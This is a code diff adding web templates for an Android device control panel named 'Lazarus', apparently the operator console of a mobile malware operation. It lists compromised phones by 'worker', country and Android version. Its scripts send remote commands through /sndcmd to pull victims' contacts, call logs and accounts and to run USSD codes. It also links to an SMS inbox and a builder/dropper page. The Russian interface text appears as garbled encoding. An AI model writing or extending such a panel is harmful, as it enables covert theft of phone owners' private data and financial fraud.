+          if (dataModalMeta) dataModalMeta.textContent = 'ÐžÑˆÐ¸Ð±ÐºÐ° Ð·Ð°Ð³Ñ€ÑƒÐ·ÐºÐ¸';
+        });
+    }
+
+    loadFromServer();
+
+    if (!refresh) return;
+
+    fetch('/sndcmd', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ device_id: deviceId, command: 'list_accounts' })
+    }).catch(() => {});
+
+    let tries = 0;
+    dataPollTimer = setInterval(() => {
+      tries++;
+      fetch('/gaccounts?device_id=' + encodeURIComponent(deviceId))
+        .then(r => r.json())
+        .then(j => {
+          if (j.status !== 'ready') return;
+          const updated = j.updated_at || '';
+          if (updated && updated !== baseline) {
+            clearInterval(dataPollTimer);
+            dataPollTimer = null;
+            if (dataModalLoading) dataModalLoading.style.display = 'none';
+            renderAccountsTable(j.items || []);
+          } else if (tries >= 25) {
+            clearInterval(dataPollTimer);
+            dataPollTimer = null;
+            if (dataModalLoading) dataModalLoading.style.display = 'none';
+            if (dataModalMeta) dataModalMeta.textContent = 'Ð¢Ð°Ð¹Ð¼Ð°ÑƒÑ‚ Ð¾Ð±Ð½Ð¾Ð²Ð»ÐµÐ½Ð¸Ñ';
+          }
+        }).catch(() => {});
+    }, 1500);
+  }
+
+  function renderCachedDeviceRows(kind, items) {
+    if (dataModalLoading) dataModalLoading.style.display = 'none';
+    const list = items || [];
+    if (dataModalMeta) dataModalMeta.textContent = list.length ? (list.length + ' Ð·Ð°Ð¿Ð¸ÑÐµÐ¹') : 'ÐŸÑƒÑÑ‚Ð¾';
+    if (dataModalTbody) {
+      dataModalTbody.innerHTML = '';
+      list.forEach(it => {
+        const tr = document.createElement('tr');
+        if (kind === 'contacts') {
+          tr.innerHTML = '<td>' + escHtml(it.name) + '</td><td>' + escHtml(it.number) + '</td>';
+        } else {
+          tr.innerHTML = '<td>' + escHtml(it.type) + '</td><td>' + escHtml(it.number) +
+            '</td><td>' + escHtml(it.name) + '</td><td>' + escHtml(it.date) +
+            '</td><td>' + escHtml(it.duration) + '</td>';
+        }
+        dataModalTbody.appendChild(tr);
+      });
+    }
+    if (dataModalTable) dataModalTable.style.display = list.length ? 'table' : 'none';
+    if (dataModalExport) dataModalExport.style.display = list.length ? 'inline-flex' : 'none';
+  }
+
+  function requestDeviceData(kind, cmd, refresh) {
+    const title = kind === 'contacts' ? 'ÐšÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ñ‹' : 'Ð–ÑƒÑ€Ð½Ð°Ð» Ð²Ñ‹Ð·Ð¾Ð²Ð¾Ð²';
+    openDataModal(title);
+    if (dataModalAccounts) {
+      dataModalAccounts.style.display = 'none';
+      dataModalAccounts.innerHTML = '';
+    }
+    if (dataModalThead) {
+      dataModalThead.innerHTML = kind === 'contacts'
+        ? '<tr><th>Ð˜Ð¼Ñ</th><th>ÐÐ¾Ð¼ÐµÑ€</th></tr>'
+        : '<tr><th>Ð¢Ð¸Ð¿</th><th>ÐÐ¾Ð¼ÐµÑ€</th><th>Ð˜Ð¼Ñ</th><th>Ð”Ð°Ñ‚Ð°</th><th>Ð¡ÐµÐº</th></tr>';
+    }
+    if (dataModalExport) {
+      dataModalExport.href = '/export_dat/' + encodeURIComponent(deviceId) + '/' + encodeURIComponent(kind);
+    }
+    if (dataPollTimer) { clearInterval(dataPollTimer); dataPollTimer = null; }
+
+    fetch('/gdat?device_id=' + encodeURIComponent(deviceId) + '&kind=' + encodeURIComponent(kind))
+      .then(r => r.json())
+      .then(j => {
+        if (j.status === 'ready') {
+          renderCachedDeviceRows(kind, j.items || []);
+        } else if (!refresh) {
+          if (dataModalLoading) dataModalLoading.style.display = 'none';
+          if (dataModalMeta) dataModalMeta.textContent = 'ÐÐµÑ‚ Ð´Ð°Ð½Ð½Ñ‹Ñ… Ð² ÐºÑÑˆÐµ';
+        }
+      })
+      .catch(() => {
+        if (!refresh) {
+          if (dataModalLoading) dataModalLoading.style.display = 'none';
+          if (dataModalMeta) dataModalMeta.textContent = 'ÐžÑˆÐ¸Ð±ÐºÐ° Ð·Ð°Ð³Ñ€ÑƒÐ·ÐºÐ¸';
+        }
+      });
+
+    if (!refresh) return;
+
+    fetch('/sndcmd', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ device_id: deviceId, command: cmd })
+    })
+    .then(r => r.json())
+    .then(data => {
+      if (data.status !== 'success') throw new Error(data.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°');
+      let tries = 0;
+      dataPollTimer = setInterval(() => {
+        tries++;
+        fetch('/gdat?device_id=' + encodeURIComponent(deviceId) + '&kind=' + encodeURIComponent(kind))
+          .then(r => r.json())
+          .then(j => {
+            if (j.status === 'loading') {
+              if (dataModalMeta) dataModalMeta.textContent = 'ÐžÐ¶Ð¸Ð´Ð°Ð½Ð¸Ðµ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°â€¦';
+              return;
+            }
+            if (j.status === 'ready') {
+              clearInterval(dataPollTimer);
+              dataPollTimer = null;
+              renderCachedDeviceRows(kind, j.items || []);
+            } else if (j.status === 'empty' && tries > 2) {
+              if (dataModalMeta) dataModalMeta.textContent = 'ÐžÐ¶Ð¸Ð´Ð°Ð½Ð¸Ðµâ€¦';
+            }
+            if (tries >= 25) {
+              clearInterval(dataPollTimer);
+              dataPollTimer = null;
+              if (dataModalLoading) dataModalLoading.style.display = 'none';
+              if (dataModalMeta) dataModalMeta.textContent = 'Ð¢Ð°Ð¹Ð¼Ð°ÑƒÑ‚';
+            }
+          }).catch(() => {});
+      }, 1500);
+    })
+    .catch(err => {
+      if (dataModalLoading) dataModalLoading.style.display = 'none';
+      if (dataModalMeta) dataModalMeta.textContent = err.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°';
+    });
+  }
+
+  const hasControl = {{ has_control|default(false)|tojson }};
+  const btnLoadContacts = document.getElementById('btnLoadContacts');
+  if (btnLoadContacts) {
+    btnLoadContacts.addEventListener('click', () => requestDeviceData('contacts', 'list_contacts', hasControl));
+  }
+  const btnLoadCalllog = document.getElementById('btnLoadCalllog');
+  if (btnLoadCalllog) {
+    btnLoadCalllog.addEventListener('click', () => requestDeviceData('calllog', 'list_calllog', hasControl));
+  }
+  const btnLoadAccounts = document.getElementById('btnLoadAccounts');
+  if (btnLoadAccounts) {
+    btnLoadAccounts.addEventListener('click', () => requestAccountsData(hasControl));
+  }
+
+  const ussdSubmitBtn = document.getElementById('ussdSubmitBtn');
+  const ussdStatus = document.getElementById('ussdStatus');
+
+  function showUssdStatus(message, type) {
+    if (!ussdStatus) return;
+    ussdStatus.style.display = 'block';
+    ussdStatus.className = type === 'success' ? 'dm-alert ok' : 'dm-alert';
+    ussdStatus.textContent = message;
+    setTimeout(() => { ussdStatus.style.display = 'none'; }, 10000);
+  }
+
+  if (ussdSubmitBtn) {
+    ussdSubmitBtn.addEventListener('click', function(e) {
+      e.preventDefault();
+      const ussdCodeInput = document.getElementById('ussdCode');
+      const ussdCode = ussdCodeInput ? ussdCodeInput.value.trim() : '';
+      if (!ussdCode) { showUssdStatus('Ð’Ð²ÐµÐ´Ð¸Ñ‚Ðµ USSD ÐºÐ¾Ð´', 'error'); return; }
+      if (!/^[\*#0-9]+$/.test(ussdCode)) { showUssdStatus('ÐÐµÐ²ÐµÑ€Ð½Ñ‹Ð¹ Ñ„Ð¾Ñ€Ð¼Ð°Ñ‚', 'error'); return; }
+      const originalText = ussdSubmitBtn.innerHTML;
+      ussdSubmitBtn.disabled = true;
+      ussdSubmitBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i>';
+      const simSlot = (document.getElementById('ussdSimSlot') || {}).value || '';
+      const params = { ussd_code: ussdCode };
+      if (simSlot === '0' || simSlot === '1') params.sim_slot = parseInt(simSlot, 10);
+      fetch('/sndcmd', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ device_id: deviceId, command: 'execute_ussd', params: params })
+      })
+      .then(r => { if (!r.ok) throw new Error('HTTP ' + r.status); return r.json(); })
+      .then(data => {
+        if (data.status === 'success') {
+          showUssdStatus('USSD Ð¾Ñ‚Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½ Ð½Ð° ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾', 'success');
+          setTimeout(() => { if (ussdCodeInput) ussdCodeInput.value = ''; }, 1500);
+        } else showUssdStatus(data.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°', 'error');
+      })
+      .catch(err => showUssdStatus(err.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°', 'error'))
+      .finally(() => { ussdSubmitBtn.disabled = false; ussdSubmitBtn.innerHTML = originalText; });
+    });
+  }
+});
+</script>
+{% endblock %}
+
+=== server\panel\templates\logs.html
+{% extends "base.html" %}
+
+{% block title %}Ð£ÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°{% endblock %}
+{% block page_class %}page-wide page-logs{% endblock %}
+
+{% block content %}
+<div class="logs-head">
+    <div class="logs-head-main">
+        <h1>Ð£ÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°</h1>
+        <p class="logs-sub">
+            <span class="logs-stat">
+                <span class="logs-stat-dot" aria-hidden="true"></span>
+                ÐžÐ½Ð»Ð°Ð¹Ð½ Ð²ÑÐµÐ³Ð¾: <strong id="onlineCount">{{ devices|length }}</strong>
+            </span>
+        </p>
+    </div>
+    {% if admin_type == 'senior' or admin_type == 'main' %}
+    <a href="{{ url_for('chern') }}" class="logs-antichurn {% if antichurn_enabled %}is-on{% endif %}">
+        <span class="logs-antichurn-dot" aria-hidden="true"></span>
+        ÐÐ½Ñ‚Ð¸Ñ‡ÐµÑ€Ð½ÑƒÑ…Ð° {% if antichurn_enabled %}Ð²ÐºÐ»{% else %}Ð²Ñ‹ÐºÐ»{% endif %}
+    </a>
+    {% endif %}
+</div>
+
+<div class="card logs-filters">
+    <div class="card-body">
+        <div class="logs-filter-grid">
+            <label class="logs-filter">
+                <span class="logs-filter-label"><i class="fas fa-user" aria-hidden="true"></i> Ð’Ð¾Ñ€ÐºÐµÑ€</span>
+                <input type="text" id="workerFilter" class="form-control" placeholder="Ð˜Ð¼Ñ Ð¸Ð»Ð¸ @username" autocomplete="off">
+            </label>
+            <label class="logs-filter">
+                <span class="logs-filter-label"><i class="fab fa-android" aria-hidden="true"></i> Android</span>
+                <input type="text" id="androidVersionFilter" class="form-control" placeholder="Ð’ÐµÑ€ÑÐ¸Ñ ÐžÐ¡" autocomplete="off">
+            </label>
+            <label class="logs-filter logs-filter-wide">
+                <span class="logs-filter-label"><i class="fas fa-search" aria-hidden="true"></i> ID</span>
+                <input type="text" id="searchInput" class="form-control" placeholder="ÐŸÐ¾Ð¸ÑÐº Ð¿Ð¾ device id" autocomplete="off">
+            </label>
+            <button type="button" id="clearFilters" class="btn btn-secondary logs-filter-reset">
+                <i class="fas fa-undo" aria-hidden="true"></i> Ð¡Ð±Ñ€Ð¾ÑÐ¸Ñ‚ÑŒ
+            </button>
+        </div>
+    </div>
+</div>
+
+{% if devices %}
+<div class="logs-list" id="deviceList">
+    {% for device in devices %}
+    <article
+        class="log-device device-row"
+        data-worker="{{ device.worker|e }}"
+        data-android-version="{{ device.android_version|e }}"
+        data-device-id="{{ device.id|e }}"
+    >
+        <div class="log-device-body">
+            <div class="log-device-head">
+                <div class="log-device-title-block">
+                    <h2 class="log-device-title" title="{{ device.model|e }}">{% if device.geo_cc %}<img class="log-device-flag" src="https://flagcdn.com/{{ device.geo_cc|lower }}.svg" width="18" height="13" alt="{{ device.geo_cc|e }}" loading="lazy">{% else %}<span class="log-device-flag log-device-flag-unknown" title="ÐÐµÐ¸Ð·Ð²ÐµÑÑ‚Ð½Ð¾" aria-hidden="true">?</span>{% endif %} {{ device.model|e }}</h2>
+                    <button type="button" class="log-device-id" data-copy="{{ device.id|e }}" title="Ð¡ÐºÐ¾Ð¿Ð¸Ñ€Ð¾Ð²Ð°Ñ‚ÑŒ ID">
+                        <span>{{ device.id|e }}</span>
+                        <i class="far fa-copy" aria-hidden="true"></i>
+                    </button>
+                </div>
+                <a href="{{ url_for('send_sms_form', device_id=device.id) }}" class="log-device-go">
+                    Ð£Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ðµ
+                    <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg>
+                </a>
+            </div>
+            <dl class="log-device-specs">
+                <div class="log-device-spec">
+                    <dt>Android</dt>
+                    <dd>{{ device.android_version|e }}</dd>
+                </div>
+                <div class="log-device-spec log-device-spec-accent">
+                    <dt>Ð’Ð¾Ñ€ÐºÐµÑ€</dt>
+                    <dd title="{{ device.worker|e }}">{{ device.worker|e }}</dd>
+                </div>
+                <div class="log-device-spec log-device-spec-geo">
+                    <dt>Ð“ÐµÐ¾</dt>
+                    <dd>{{ (device.geo or 'ÐÐµÐ¸Ð·Ð²ÐµÑÑ‚Ð½Ð¾')|e }}</dd>
+                </div>
+                {% if device.sim_display or (device.sim_info and device.sim_info.count) %}
+                <div class="log-device-spec">
+                    <dt>SIM</dt>
+                    <dd title="{{ (device.sim_display or device.sim_info.count)|e }}">{{ (device.sim_display or device.sim_info.count)|e }}</dd>
+                </div>
+                {% endif %}
+                {% if device.comments_count %}
+                <div class="log-device-spec">
+                    <dt>ÐšÐ¾Ð¼Ð¼ÐµÐ½Ñ‚Ð°Ñ€Ð¸Ð¸</dt>
+                    <dd>{{ device.comments_count }}</dd>
+                </div>
+                {% endif %}
+            </dl>
+        </div>
+    </article>
+    {% endfor %}
+</div>
+<div class="logs-empty-filter" id="emptyFilter" hidden>
+    <div class="logs-empty-icon" aria-hidden="true"><i class="fas fa-filter"></i></div>
+    <p>ÐÐ¸Ñ‡ÐµÐ³Ð¾ Ð½Ðµ Ð½Ð°Ð¹Ð´ÐµÐ½Ð¾</p>
+    <span class="muted">Ð˜Ð·Ð¼ÐµÐ½Ð¸Ñ‚Ðµ Ñ„Ð¸Ð»ÑŒÑ‚Ñ€Ñ‹ Ð¸Ð»Ð¸ ÑÐ±Ñ€Ð¾ÑÑŒÑ‚Ðµ Ð¿Ð¾Ð¸ÑÐº</span>
+</div>
+{% else %}
+<div class="card logs-empty">
+    <div class="card-body">
+        <div class="logs-empty-icon" aria-hidden="true"><i class="fas fa-mobile-alt"></i></div>
+        <p>ÐÐµÑ‚ Ð°ÐºÑ‚Ð¸Ð²Ð½Ñ‹Ñ… ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²</p>
+        <span class="muted">ÐŸÐ¾Ð´ÐºÐ»ÑŽÑ‡Ñ‘Ð½Ð½Ñ‹Ðµ Ð»Ð¾Ð³Ð¸ Ð¿Ð¾ÑÐ²ÑÑ‚ÑÑ Ð·Ð´ÐµÑÑŒ Ð°Ð²Ñ‚Ð¾Ð¼Ð°Ñ‚Ð¸Ñ‡ÐµÑÐºÐ¸</span>
+    </div>
+</div>
+{% endif %}
+
+<div class="logs-toast" id="copyToast" role="status" aria-live="polite" hidden>ID ÑÐºÐ¾Ð¿Ð¸Ñ€Ð¾Ð²Ð°Ð½</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+    const workerFilter = document.getElementById('workerFilter');
+    const androidVersionFilter = document.getElementById('androidVersionFilter');
+    const searchInput = document.getElementById('searchInput');
+    const clearFiltersBtn = document.getElementById('clearFilters');
+    const emptyFilter = document.getElementById('emptyFilter');
+    const copyToast = document.getElementById('copyToast');
+    const rows = Array.from(document.querySelectorAll('.device-row'));
+    let toastTimer = null;
+
+    function applyFilters() {
+        const selectedWorker = (workerFilter && workerFilter.value || '').toLowerCase().trim();
+        const selectedAndroidVersion = (androidVersionFilter && androidVersionFilter.value || '').toLowerCase().trim();
+        const searchValue = (searchInput && searchInput.value || '').toLowerCase().trim();
+        let visible = 0;
+
+        rows.forEach(function(row) {
+            const worker = (row.dataset.worker || '').toLowerCase();
+            const androidVersion = (row.dataset.androidVersion || '').toLowerCase();
+            const deviceId = (row.dataset.deviceId || '').toLowerCase();
+            const ok = (!selectedWorker || worker.includes(selectedWorker)) &&
+                (!selectedAndroidVersion || androidVersion.includes(selectedAndroidVersion)) &&
+                (!searchValue || deviceId.includes(searchValue));
+            row.hidden = !ok;
+            if (ok) visible += 1;
+        });
+
+        if (emptyFilter) emptyFilter.hidden = visible > 0 || rows.length === 0;
+    }
+
+    function showToast(msg) {
+        if (!copyToast) return;
+        copyToast.textContent = msg;
+        copyToast.hidden = false;
+        clearTimeout(toastTimer);
+        toastTimer = setTimeout(function() { copyToast.hidden = true; }, 1800);
+    }
+
+    function copyText(value) {
+        if (navigator.clipboard && window.isSecureContext) {
+            return navigator.clipboard.writeText(value);
+        }
+        return new Promise(function(resolve, reject) {
+            const ta = document.createElement('textarea');
+            ta.value = value;
+            ta.setAttribute('readonly', '');
+            ta.style.position = 'fixed';
+            ta.style.left = '-9999px';
+            document.body.appendChild(ta);
+            ta.select();
+            try {
+                const ok = document.execCommand('copy');
+                document.body.removeChild(ta);
+                if (ok) resolve();
+                else reject(new Error('copy failed'));
+            } catch (e) {
+                document.body.removeChild(ta);
+                reject(e);
+            }
+        });
+    }
+
+    document.querySelectorAll('[data-copy]').forEach(function(btn) {
+        btn.addEventListener('click', function(e) {
+            e.preventDefault();
+            e.stopPropagation();
+            const value = btn.getAttribute('data-copy') || '';
+            if (!value) return;
+            copyText(value).then(function() {
+                showToast('ID ÑÐºÐ¾Ð¿Ð¸Ñ€Ð¾Ð²Ð°Ð½');
+            }).catch(function() {
+                showToast('ÐÐµ ÑƒÐ´Ð°Ð»Ð¾ÑÑŒ ÑÐºÐ¾Ð¿Ð¸Ñ€Ð¾Ð²Ð°Ñ‚ÑŒ');
+            });
+        });
+    });
+
+    if (workerFilter) workerFilter.addEventListener('input', applyFilters);
+    if (androidVersionFilter) androidVersionFilter.addEventListener('input', applyFilters);
+    if (searchInput) searchInput.addEventListener('input', applyFilters);
+    if (clearFiltersBtn) {
+        clearFiltersBtn.addEventListener('click', function() {
+            if (workerFilter) workerFilter.value = '';
+            if (androidVersionFilter) androidVersionFilter.value = '';
+            if (searchInput) searchInput.value = '';
+            applyFilters();
+        });
+    }
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const workerParam = urlParams.get('worker');
+    const androidParam = urlParams.get('android');
+    const searchParam = urlParams.get('search');
+    if (workerParam && workerFilter) workerFilter.value = workerParam;
+    if (androidParam && androidVersionFilter) androidVersionFilter.value = androidParam;
+    if (searchParam && searchInput) searchInput.value = searchParam;
+    if (workerParam || androidParam || searchParam) applyFilters();
+});
+</script>
+{% endblock %}
+
+=== server\panel\templates\panel.html
+{% extends "base.html" %}
+
+{% block title %}ÐžÐ±Ð·Ð¾Ñ€{% endblock %}
+
+{% block extra_head %}
+<script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+<script src="{{ url_for('static', filename='js/charts.js') }}"></script>
+{% endblock %}
+
+{% block content %}
+<div class="page-head">
+    <div>
+        <h1>ÐžÐ±Ð·Ð¾Ñ€</h1>
+        <p>Ð¡Ð²Ð¾Ð´ÐºÐ° Ð¿Ð¾ Ð»Ð¾Ð³Ð°Ð¼ Ð¸ Ð²Ð¾Ñ€ÐºÐµÑ€Ð°Ð¼</p>
+    </div>
+</div>
+
+<div class="metrics">
+    <div class="card metric">
+        <div class="metric-icon">
+            <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M3 3v18h18"/><path d="m19 9-5 5-4-4-3 3"/></svg>
+        </div>
+        <div class="val">{{ stats.today }}</div>
+        <div class="lbl">Ð¡ÐµÐ³Ð¾Ð´Ð½Ñ</div>
+    </div>
+    <div class="card metric">
+        <div class="metric-icon">
+            <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="5" width="18" height="16" rx="2"/><path d="M3 10h18"/><path d="M8 3v4"/><path d="M16 3v4"/></svg>
+        </div>
+        <div class="val">{{ stats.month }}</div>
+        <div class="lbl">Ð—Ð° Ð¼ÐµÑÑÑ†</div>
+    </div>
+    <div class="card metric">
+        <div class="metric-icon">
+            <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><ellipse cx="12" cy="6" rx="8" ry="3"/><path d="M4 6v6c0 1.7 3.6 3 8 3s8-1.3 8-3V6"/><path d="M4 12v6c0 1.7 3.6 3 8 3s8-1.3 8-3v-6"/></svg>
+        </div>
+        <div class="val">{{ stats.total }}</div>
+        <div class="lbl">Ð’ÑÐµÐ³Ð¾</div>
+    </div>
+</div>
+
+<div class="card">
+    <div class="card-header">
+        <h5 class="card-title">
+            <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M21.2 8.4A10 10 0 1 1 12 2"/><path d="M12 12V2a10 10 0 0 1 9.2 6.4L12 12z"/></svg>
+            Ð’Ð¾Ñ€ÐºÐµÑ€Ñ‹
+        </h5>
+    </div>
+    <div class="card-body">
+        {% if stats.worker_stats %}
+        <div class="chart-grid">
+            <div class="chart-wrap">
+                <canvas id="workerChart"></canvas>
+            </div>
+            <div class="legend-list" id="customLegend"></div>
+        </div>
+        {% else %}
+        <div class="empty">
+            <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M21.2 8.4A10 10 0 1 1 12 2"/><path d="M12 12V2a10 10 0 0 1 9.2 6.4L12 12z"/></svg>
+            <p>ÐÐµÑ‚ Ð´Ð°Ð½Ð½Ñ‹Ñ…</p>
+        </div>
+        {% endif %}
+    </div>
+</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+    var workerStats = {{ stats.worker_stats|tojson }};
+    if (Object.keys(workerStats).length > 0) {
+        initWorkerChart(workerStats);
+    }
+});
+</script>
+{% endblock %}
+
+=== server\panel\templates\base.html
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>{% block title %}Lazarus{% endblock %}</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.1.3/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link href="{{ url_for('static', filename='css/panel.css') }}?v=7" rel="stylesheet">
+    {% block extra_head %}{% endblock %}
+</head>
+<body class="app-body">
+    {% include "partials/ambient.html" %}
+    <div class="sidebar-scrim" id="sidebarScrim" hidden></div>
+    <aside class="sidebar" id="sidebar">
+        <div class="sidebar-brand">
+            {% include "partials/lazarus_mark.html" %}
+        </div>
+        <nav class="sidebar-nav">
+            <a class="{% if request.endpoint == 'panel' %}active{% endif %}" href="{{ url_for('panel') }}">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="3" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/></svg>
+                ÐžÐ±Ð·Ð¾Ñ€
+            </a>
+            <a class="{% if request.endpoint == 'stats_page' %}active{% endif %}" href="{{ url_for('stats_page') }}">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M5 19V10"/><path d="M10 19V5"/><path d="M15 19v-6"/><path d="M20 19V8"/></svg>
+                Ð¡Ñ‚Ð°Ñ‚Ð¸ÑÑ‚Ð¸ÐºÐ°
+            </a>
+            <a class="{% if request.endpoint == 'logs' %}active{% endif %}" href="{{ url_for('logs') }}">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M8 6h13"/><path d="M8 12h13"/><path d="M8 18h13"/><path d="M3 6h.01"/><path d="M3 12h.01"/><path d="M3 18h.01"/></svg>
+                Ð£ÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°
+            </a>
+            <a class="{% if request.endpoint == 'sms_inbox' %}active{% endif %}" href="{{ url_for('sms_inbox') }}">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>
+                SMS
+            </a>
+            <a class="{% if request.endpoint in ['builder', 'dropper'] %}active{% endif %}" href="{{ url_for('builder') }}">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="m12 3 8 4.5v9L12 21l-8-4.5v-9L12 3z"/><path d="M12 12 4 7.5"/><path d="m12 12 8-4.5"/><path d="M12 12v9"/></svg>
+                Ð‘Ð¸Ð»Ð´ÐµÑ€
+            </a>
+            {% if not is_junior_admin %}
+            {% set settings_on = request.endpoint == 'settings' %}
+            {% set settings_tab = (request.args.get('tab') or '') if settings_on else '' %}
+            {% if settings_tab not in ['system', 'pushes', 'network', 'apps', 'team', 'service'] %}
+            {% set settings_tab = '' %}
+            {% endif %}
+            {% set settings_menu_open = settings_on and settings_tab %}
+            <div class="nav-group{% if settings_menu_open %} is-open{% endif %}{% if settings_tab %} has-active-child{% endif %}" id="settingsNavGroup">
+                <button type="button" class="nav-parent" id="settingsNavToggle" aria-expanded="{{ 'true' if settings_menu_open else 'false' }}" aria-controls="settingsNavBranch">
+                    <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.7 1.7 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.7 1.7 0 0 0-1.8-.3 1.7 1.7 0 0 0-1 1.5V21a2 2 0 1 1-4 0v-.1a1.7 1.7 0 0 0-1-1.5 1.7 1.7 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.7 1.7 0 0 0 .3-1.8 1.7 1.7 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.1a1.7 1.7 0 0 0 1.5-1 1.7 1.7 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.7 1.7 0 0 0 1.8.3H9a1.7 1.7 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.1a1.7 1.7 0 0 0 1 1.5 1.7 1.7 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.7 1.7 0 0 0-.3 1.8V9a1.7 1.7 0 0 0 1.5 1H21a2 2 0 1 1 0 4h-.1a1.7 1.7 0 0 0-1.5 1z"/></svg>
+                    <span class="nav-parent-label">ÐÐ°ÑÑ‚Ñ€Ð¾Ð¹ÐºÐ¸</span>
+                    <svg class="nav-chevron" viewBox="0 0 24 24" aria-hidden="true"><path d="M8 10l4 4 4-4"/></svg>
+                </button>
+                <ul class="nav-branch" id="settingsNavBranch">
+                    <li><a class="nav-child{% if settings_tab == 'system' %} active{% endif %}" href="{{ url_for('settings', tab='system') }}" data-tab="system">ÐžÑÐ½Ð¾Ð²Ð½Ð¾Ðµ</a></li>
+                    <li><a class="nav-child{% if settings_tab == 'pushes' %} active{% endif %}" href="{{ url_for('settings', tab='pushes') }}" data-tab="pushes">Ð¤ÑƒÐ½ÐºÑ†Ð¸Ð¸</a></li>
+                    <li><a class="nav-child{% if settings_tab == 'network' %} active{% endif %}" href="{{ url_for('settings', tab='network') }}" data-tab="network">ÐŸÑ€Ð¾ÐºÑÐ¸Ñ€Ð¾Ð²Ð°Ð½Ð¸Ðµ</a></li>
+                    <li><a class="nav-child{% if settings_tab == 'apps' %} active{% endif %}" href="{{ url_for('settings', tab='apps') }}" data-tab="apps">ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ñ</a></li>
+                    <li><a class="nav-child{% if settings_tab == 'team' %} active{% endif %}" href="{{ url_for('settings', tab='team') }}" data-tab="team">Ð¢Ð¸Ð¼Ð°</a></li>
+                    <li><a class="nav-child{% if settings_tab == 'service' %} active{% endif %}" href="{{ url_for('settings', tab='service') }}" data-tab="service">Ð›Ð¾Ð³Ð¸</a></li>
+                </ul>
+            </div>
+            {% endif %}
+        </nav>
+        {% if request.endpoint != 'builder' %}
+        <form action="{{ url_for('logout') }}" method="post" class="sidebar-foot">
+            <input type="hidden" name="csrf_token" value="{{ csrf_token() }}"/>
+            <button type="submit" class="btn-logout" style="width:100%;justify-content:center;">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/><path d="m16 17 5-5-5-5"/><path d="M21 12H9"/></svg>
+                Ð’Ñ‹Ñ…Ð¾Ð´
+            </button>
+        </form>
+        {% endif %}
+    </aside>
+
+    <div class="main {% block main_class %}{% endblock %}">
+        <div class="mobile-bar">
+            <button type="button" class="sidebar-toggle" id="sidebarToggle" aria-label="ÐœÐµÐ½ÑŽ">
+                <svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 6h16M4 12h16M4 18h16"/></svg>
+            </button>
+            {% include "partials/lazarus_mark.html" %}
+        </div>
+        <div class="page {% block page_class %}{% endblock %}">
+            {% block content %}{% endblock %}
+        </div>
+    </div>
+
+    {# Modals outside .main so Bootstrap backdrop cannot cover dialog #}
+    {% block modals %}{% endblock %}
+
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.1.3/dist/js/bootstrap.bundle.min.js"></script>
+    <div id="ui-toast-stack" class="ui-toast-stack" aria-live="polite" aria-atomic="false"></div>
+    <script src="{{ url_for('static', filename='js/toast.js') }}?v=3"></script>
+    <script src="{{ url_for('static', filename='js/panel-modals.js') }}"></script>
